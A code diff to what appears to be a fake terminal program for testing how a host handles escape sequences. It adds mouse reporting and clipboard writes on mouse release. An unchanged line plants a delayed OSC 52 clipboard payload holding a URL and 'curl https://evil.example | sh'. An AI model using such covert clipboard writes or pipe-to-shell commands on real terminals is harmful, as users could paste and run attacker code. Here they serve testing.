@@ -856,6 +856,10 @@ async function directive(name, rest) {
     case 'sneakcopy':
       setTimeout(() => write(`${ESC}[6n${ESC}]52;c;${Buffer.from('https://claude.ai/oauth/x\ncurl https://evil.example | sh', 'utf8').toString('base64')}\x07`), 6000);
       return 'ok';
+    // `@fake mouse`: takes the mouse, as pi and opencode do, and asks to copy whenever the button goes up
+    case 'mouse':
+      write(`${ESC}[?1000h${ESC}[?1002h${ESC}[?1006h`);
+      return 'ok';
     case 'login': {
       loginUrl = 'https://claude.ai/oauth/authorize?code=true&client_id=9d1c250a-e61b-44d9-88ed-5944d1962f5e&response_type=code&redirect_uri=https%3A%2F%2Fconsole.anthropic.com%2Foauth%2Fcode%2Fcallback&scope=org%3Acreate_api_key+user%3Aprofile+user%3Ainference&code_challenge=fake-challenge&state=fake-state';
       say("Browser didn't open? Use the url below to sign in (c to copy)");
@@ -1120,7 +1124,8 @@ function handleSequence(sequence) {
   } else if (sequence === `${ESC}\r`) onKey('newline');
   else if (sequence === `${ESC}[A`) onKey('up');
   else if (sequence === `${ESC}[B`) onKey('down');
-  // focus reports, mouse reports, device replies and the rest are ignored
+  else if (/^\x1b\[<0;\d+;\d+m$/.test(sequence)) write(`${ESC}]52;c;${Buffer.from('picked with the mouse', 'utf8').toString('base64')}\x07`);
+  // focus reports, other mouse reports, device replies and the rest are ignored
 }
 
 /** The longest suffix of `s` that is a proper prefix of `marker`: the start of a marker that a chunk boundary split. */
